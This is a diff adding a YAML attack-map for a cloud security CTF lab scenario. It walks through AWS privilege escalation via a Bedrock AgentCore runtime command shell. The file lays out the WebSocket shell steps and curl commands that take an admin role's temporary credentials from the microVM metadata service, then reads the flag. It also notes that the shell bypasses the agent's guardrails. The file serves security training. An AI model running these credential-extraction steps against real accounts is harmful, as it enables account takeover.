@@ -1,0 +1,138 @@
+attackMap:
+  nodes:
+    - id: starting-principal
+      label: Starting User
+      type: principal
+      subType: iam-user
+      arn: arn:aws:iam::{account_id}:user/pl-prod-bedrock-008-to-admin-starting-user
+      access:
+        type: assumed-breach-credentials
+      description: >
+        You have gained access to this principal's AWS IAM credentials. These could have been
+        obtained through many real-world vectors: phishing a developer and gaining access to their
+        workstation, compromising a browser session, exploiting a vulnerable workload running in
+        this AWS account, discovering credentials in a public S3 bucket, or finding them hardcoded
+        in source code or a CI/CD pipeline.
+
+        Regardless of how you obtained them, you are now operating as this principal. This IAM user
+        has a single meaningful permission: bedrock-agentcore:InvokeAgentRuntimeCommandShell scoped
+        to all resources. No iam:PassRole is required — the privileged execution role is already
+        attached to the pre-existing target runtime.
+
+    - id: target-runtime
+      label: Target Runtime
+      type: resource
+      subType: bedrock-agent
+      arn: arn:aws:bedrock-agentcore:{region}:{account_id}:runtimes/pl-prod-bedrock-008-to-admin-target-runtime
+      description: >
+        This is a pre-deployed AgentCore Runtime with an admin execution role already attached and
+        IAM configured as its Inbound Auth type. It runs on a Firecracker microVM that exposes the
+        MicroVM Metadata Service (MMDS) at 169.254.169.254. InvokeAgentRuntimeCommandShell opens a
+        persistent interactive WebSocket shell session as root inside the microVM, completely
+        bypassing the agent process, model, and any configured guardrails. Unlike the bedrock-004
+        single-command POST, this gives the attacker a full PTY with stdin/stdout framing over
+        binary WebSocket frames.
+
+        JWT-authenticated runtimes are not vulnerable to this technique — only runtimes using IAM
+        Inbound Auth can be targeted this way. The runtime must have been created or redeployed
+        after June 5, 2026 for the command shell endpoint to be available.
+
+    - id: target-role
+      label: Admin Role
+      type: principal
+      subType: iam-role
+      isAdmin: true
+      arn: arn:aws:iam::{account_id}:role/pl-prod-bedrock-008-to-admin-target-role
+      description: >
+        This IAM role has AdministratorAccess and is pre-attached as the execution role for the
+        target runtime. By extracting its temporary credentials from the MicroVM Metadata Service
+        through the WebSocket shell session, you gain full administrative access to the AWS
+        account — including the ability to read the CTF flag from SSM Parameter Store.
+
+    - id: ctf-flag
+      label: CTF Flag
+      type: resource
+      subType: ssm-parameter
+      isTarget: true
+      arn: arn:aws:ssm:{region}:{account_id}:parameter/pathfinding-labs/flags/bedrock-008-to-admin
+      description: >
+        The CTF flag for this scenario, stored as an SSM Parameter Store parameter. Retrieving it
+        requires ssm:GetParameter permission on this specific parameter, which the AdministratorAccess
+        policy attached to the admin role provides. Successfully reading this flag proves end-to-end
+        exploitation of the InvokeAgentRuntimeCommandShell privilege escalation path.
+
+  edges:
+    - from: starting-principal
+      to: target-runtime
+      label: bedrock-agentcore:InvokeAgentRuntimeCommandShell
+      description: >
+        Open a WebSocket shell session on the target runtime by connecting to the
+        wss://bedrock-agentcore.<region>.amazonaws.com/runtimes/<url-encoded-arn>/ws/shells
+        endpoint with a SigV4-signed upgrade request and a session ID header of at least 33
+        characters. Once connected, send commands as binary frames with a 0x00 (stdin) channel
+        prefix and read output from 0x01 (PTY output) frames. Use the shell to query the MicroVM
+        Metadata Service at 169.254.169.254 via IMDSv2 and extract the execution role's temporary
+        credentials.
+      hints:
+        - >
+          Open a WebSocket shell on the runtime using InvokeAgentRuntimeCommandShell. The
+          connection uses SigV4-signed WebSocket upgrade to a /ws/shells endpoint. Once the shell
+          is active, send commands as binary frames with a 0x00 stdin prefix and read the PTY
+          output from 0x01 frames. Use the IMDSv2 flow inside the shell: PUT to /latest/api/token
+          for a session token, then GET /latest/meta-data/iam/security-credentials/<role-name>
+          with that token to dump the execution role credentials.
+        - >
+          Parse the credential JSON from the PTY output frames for AccessKeyId, SecretAccessKey,
+          and Token, then export them as environment variables to operate as the admin role from
+          your local machine. The shell session persists for up to one hour and can be reconnected
+          with ?shellId= if needed.
+        - Browse to https://pathfinding.cloud/paths/bedrock-008 for technique details.
+      commands:
+        - description: List runtimes to identify the target and confirm its Inbound Auth type
+          command: aws bedrock-agentcore list-agent-runtimes
+        - description: Confirm the execution role ARN and Inbound Auth configuration
+          command: aws bedrock-agentcore get-agent-runtime --agent-runtime-id pl-prod-bedrock-008-to-admin-target-runtime
+        - description: Open a WebSocket shell session and send an MMDS credential extraction command via stdin frames
+          command: >
+            # Connect to wss://bedrock-agentcore.<region>.amazonaws.com/runtimes/<url-encoded-arn>/ws/shells
+            # with SigV4 auth and X-Bedrock-AgentCore-Session-Id header (>= 33 chars).
+            # Send binary frame: 0x00 + 'TOKEN=$(curl -s -X PUT "http://169.254.169.254/latest/api/token"
+            #   -H "X-aws-ec2-metadata-token-ttl-seconds: 21600")
+            #   && ROLE=$(curl -s -H "X-aws-ec2-metadata-token: $TOKEN"
+            #   http://169.254.169.254/latest/meta-data/iam/security-credentials/)
+            #   && curl -s -H "X-aws-ec2-metadata-token: $TOKEN"
+            #   http://169.254.169.254/latest/meta-data/iam/security-credentials/$ROLE\n'
+            # Read 0x01 PTY output frames for the credential JSON response.
+
+    - from: target-runtime
+      to: target-role
+      label: MMDS credential extraction
+      description: >
+        The shell session returns temporary credentials for the admin execution role via the
+        MicroVM Metadata Service in the PTY output frames. Export the AccessKeyId, SecretAccessKey,
+        and Token to operate locally as the admin role.
+      hints: []
+      commands:
+        - description: Export the extracted credentials as environment variables
+          command: |
+            export AWS_ACCESS_KEY_ID="<AccessKeyId from response>"
+            export AWS_SECRET_ACCESS_KEY="<SecretAccessKey from response>"
+            export AWS_SESSION_TOKEN="<Token from response>"
+        - description: Verify admin identity
+          command: aws sts get-caller-identity
+        - description: Confirm admin access
+          command: aws ssm get-parameter --name /pathfinding-labs/flags/bedrock-008-to-admin --query 'Parameter.Value' --output text
+
+    - from: target-role
+      to: ctf-flag
+      label: ssm:GetParameter
+      description: >
+        With full administrative access via the extracted admin role credentials, read the CTF
+        flag from SSM Parameter Store to complete the challenge.
+      hints:
+        - >
+          Use ssm:GetParameter with the flag parameter name shown in the target node ARN to
+          retrieve the CTF flag value.
+      commands:
+        - description: Read the CTF flag from SSM Parameter Store
+          command: aws ssm get-parameter --name /pathfinding-labs/flags/bedrock-008-to-admin --query 'Parameter.Value' --output text
